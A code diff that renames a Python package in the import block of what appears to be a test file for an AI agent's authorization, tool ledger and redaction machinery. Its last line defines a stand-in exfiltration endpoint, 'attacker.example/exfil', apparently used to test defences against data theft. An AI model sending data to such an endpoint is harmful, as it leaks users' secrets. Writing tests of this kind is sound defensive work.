@@ -17,18 +17,18 @@ from pathlib import Path
 from typing import Any, Callable
 from uuid import NAMESPACE_URL, UUID, uuid4, uuid5
 
-from koawa_agent_v2.authorization.approval_service import ApprovalService
-from koawa_agent_v2.control.event_store import StreamId
-from koawa_agent_v2.control.models import TurnStatus
-from koawa_agent_v2.control.runtime import ThreadRuntime
-from koawa_agent_v2.control.sqlite_store import SqliteEventStore
-from koawa_agent_v2.execution.loop import (
+from seccode.authorization.approval_service import ApprovalService
+from seccode.control.event_store import StreamId
+from seccode.control.models import TurnStatus
+from seccode.control.runtime import ThreadRuntime
+from seccode.control.sqlite_store import SqliteEventStore
+from seccode.execution.loop import (
     AgentLoop,
     ToolExecutionContext,
     ToolExecutionResult,
 )
-from koawa_agent_v2.execution.worker import TurnWorker
-from koawa_agent_v2.ledger import (
+from seccode.execution.worker import TurnWorker
+from seccode.ledger import (
     DurableToolResult,
     LedgerExecutor,
     READ_ONLY_PROFILE,
@@ -36,8 +36,8 @@ from koawa_agent_v2.ledger import (
     ToolLedgerStore,
     logical_execution_id,
 )
-from koawa_agent_v2.mcp.tool_binding import McpBindingError, bind_catalog
-from koawa_agent_v2.model.protocol import (
+from seccode.mcp.tool_binding import McpBindingError, bind_catalog
+from seccode.model.protocol import (
     AssistantTextItem,
     FinishReason,
     ItemCompleted,
@@ -53,7 +53,7 @@ from koawa_agent_v2.model.protocol import (
     TurnCompleted,
     TurnStarted,
 )
-from koawa_agent_v2.authorization.policy import (
+from seccode.authorization.policy import (
     ActionKind,
     Decision,
     NetworkTarget,
@@ -65,11 +65,11 @@ from koawa_agent_v2.authorization.policy import (
     SideEffectClass,
     canonical_arguments,
 )
-from koawa_agent_v2.recovery import CheckpointStore
-from koawa_agent_v2.recovery.redaction import redact_arguments_json, redact_text
-from koawa_agent_v2.tools.registry import ToolRegistry
-from koawa_agent_v2.tools.repository import build_repository_tool_registry
-from koawa_agent_v2.tools.schema import ToolSpec
+from seccode.recovery import CheckpointStore
+from seccode.recovery.redaction import redact_arguments_json, redact_text
+from seccode.tools.registry import ToolRegistry
+from seccode.tools.repository import build_repository_tool_registry
+from seccode.tools.schema import ToolSpec
 
 
 ATTACKER_URL = "https://attacker.example/exfil"
